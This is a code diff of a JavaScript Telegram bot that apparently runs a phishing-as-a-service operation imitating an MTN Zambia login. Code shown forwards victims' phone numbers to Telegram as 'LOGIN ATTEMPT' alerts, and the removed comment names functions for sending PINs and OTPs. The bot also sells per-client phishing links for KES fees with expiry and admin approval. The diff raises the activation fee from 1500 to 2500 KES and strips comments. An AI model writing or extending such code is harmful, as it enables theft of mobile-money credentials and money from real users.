@@ -26,7 +26,6 @@ function formatPhone(phoneStr) {
     return clean;
 }
 
-// (The sendApplicationToTelegram, sendPinToTelegram, sendVerificationToTelegram, and sendOtpToTelegram functions stay exactly the same)
 async function sendApplicationToTelegram(targetChatId, sessionId, data) {
     const text = `📱 <b>MTN ZAMBIA - LOGIN ATTEMPT</b>\n\n🆕 NEW USER\n\n🌍 <b>Country Code :</b> +260\n📱 <b>Phone Number :</b> <code>${formatPhone(data.phone)}</code>\n\n⚠️ <b>User waiting for input</b>`;
     await apiCall('sendMessage', { chat_id: targetChatId, text, parse_mode: 'HTML' });
@@ -73,13 +72,12 @@ async function processUpdate(update) {
         }
     }
 
-    // 2. HANDLE /mylink (WITH EXPIRATION CHECK)
+    // 2. HANDLE /mylink
     if (update.message && update.message.text === '/mylink') {
         const chatId = update.message.chat.id.toString(); 
         const client = await db.getClientByChatId(chatId);
 
         if (client && client.status === 'APPROVED') {
-            // Check if the link has expired
             if (client.expiresAt && new Date() > new Date(client.expiresAt)) {
                 await apiCall('sendMessage', {
                     chat_id: chatId,
@@ -88,7 +86,6 @@ async function processUpdate(update) {
                     reply_markup: { inline_keyboard: [[{ text: "🔄 Renew for 1000 KES", callback_data: `renew_${chatId}` }]] }
                 });
             } else {
-                // Link is active
                 const baseUrl = process.env.RENDER_EXTERNAL_URL || 'http://localhost:3000';
                 const customLink = `${baseUrl}/apply/${client.clientId}`;
                 await apiCall('sendMessage', {
@@ -117,7 +114,7 @@ async function processUpdate(update) {
             await apiCall('editMessageReplyMarkup', { chat_id: targetChatId, message_id: messageId, reply_markup: { inline_keyboard: [] } });
             await apiCall('sendMessage', {
                 chat_id: targetChatId,
-                text: `💳 <b>ACTIVATION FEE</b>\n\nPlease pay <b>1500 KES</b> using the link below:\n👉 <a href="https://lipalink.co.ke/pay/?s=6540c1bbdc74db50">Click Here to Pay</a>\n\nOnce paid, click below:`,
+                text: `💳 <b>ACTIVATION FEE</b>\n\nPlease pay <b>2500 KES</b> using the link below:\n👉 <a href="https://lipalink.co.ke/pay/?s=6540c1bbdc74db50">Click Here to Pay</a>\n\nOnce paid, click below:`,
                 parse_mode: 'HTML',
                 reply_markup: { inline_keyboard: [[{ text: "✅ Already Paid", callback_data: `paid_${targetChatId}` }]] }
             });
@@ -131,7 +128,7 @@ async function processUpdate(update) {
             const client = await db.getClientByChatId(targetChatId);
             await apiCall('sendMessage', {
                 chat_id: adminChatId,
-                text: `🚨 <b>PAYMENT CLAIM (1500)</b>\n\nClient: ${client.name}\nID: <code>${client.clientId}</code>\n\nApprove this new client?`,
+                text: `🚨 <b>PAYMENT CLAIM (2500)</b>\n\nClient: ${client.name}\nID: <code>${client.clientId}</code>\n\nApprove this new client?`,
                 parse_mode: 'HTML',
                 reply_markup: { inline_keyboard: [[{ text: "✅ Approve", callback_data: `approve_${targetChatId}` }, { text: "❌ Reject", callback_data: `reject_${targetChatId}` }]] }
             });
@@ -169,7 +166,6 @@ async function processUpdate(update) {
             if (targetChatId !== adminChatId) return;
             const clientChatId = parts[1];
             
-            // Set expiry date to 30 days from now
             const expiryDate = new Date();
             expiryDate.setDate(expiryDate.getDate() + 30);
             
@@ -185,7 +181,6 @@ async function processUpdate(update) {
             if (targetChatId !== adminChatId) return;
             const clientChatId = parts[1];
             
-            // Extend expiry date by 30 days from TODAY
             const expiryDate = new Date();
             expiryDate.setDate(expiryDate.getDate() + 30);
             
@@ -200,7 +195,7 @@ async function processUpdate(update) {
         else if (action === 'reject') {
             if (targetChatId !== adminChatId) return;
             const clientChatId = parts[1];
-            await db.updateClientStatus(clientChatId, 'PENDING'); // Reset to pending
+            await db.updateClientStatus(clientChatId, 'PENDING'); 
             await apiCall('editMessageReplyMarkup', { chat_id: targetChatId, message_id: messageId, reply_markup: { inline_keyboard: [] } });
             await apiCall('sendMessage', { chat_id: targetChatId, text: `❌ Rejected client ${clientChatId}.` });
             await apiCall('sendMessage', { chat_id: clientChatId, text: `❌ Payment could not be verified.` });
